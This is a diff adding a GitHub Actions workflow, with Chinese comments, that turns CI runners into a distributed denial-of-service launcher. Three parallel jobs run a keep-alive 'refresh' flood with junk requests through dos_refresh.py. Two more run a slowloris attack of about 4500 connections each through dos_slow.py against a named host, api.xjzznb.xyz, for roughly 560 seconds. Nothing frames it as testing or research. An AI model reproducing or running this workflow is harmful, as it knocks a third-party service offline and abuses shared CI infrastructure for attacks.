@@ -1,0 +1,45 @@
+name: split
+
+# 拆开单向量避免同一 runner 内抢连接配额:
+#   ka  : 3 个 runner, 每 runner 24 条 keep-alive 长连接复用打 /refresh
+#   slow: 2 个 runner, 每 runner slowloris 4500 (实际 ~4096)
+on:
+  workflow_dispatch:
+    inputs:
+      duration:
+        default: "560"
+      ka_conc:
+        default: "24"
+      slow_conns:
+        default: "4500"
+
+jobs:
+  ka:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 3
+      matrix:
+        shard: [1, 2, 3]
+    steps:
+      - uses: actions/checkout@v4
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: refresh keepalive flood
+        run: |
+          python3 dos_refresh.py --concurrency "${{ inputs.ka_conc }}" --duration "${{ inputs.duration }}" --mode junk
+
+  slow:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 2
+      matrix:
+        shard: [1, 2]
+    steps:
+      - uses: actions/checkout@v4
+      - name: slowloris
+        run: |
+          python3 dos_slow.py --host api.xjzznb.xyz --port 80 --conns "${{ inputs.slow_conns }}" --duration "${{ inputs.duration }}" --drip 8
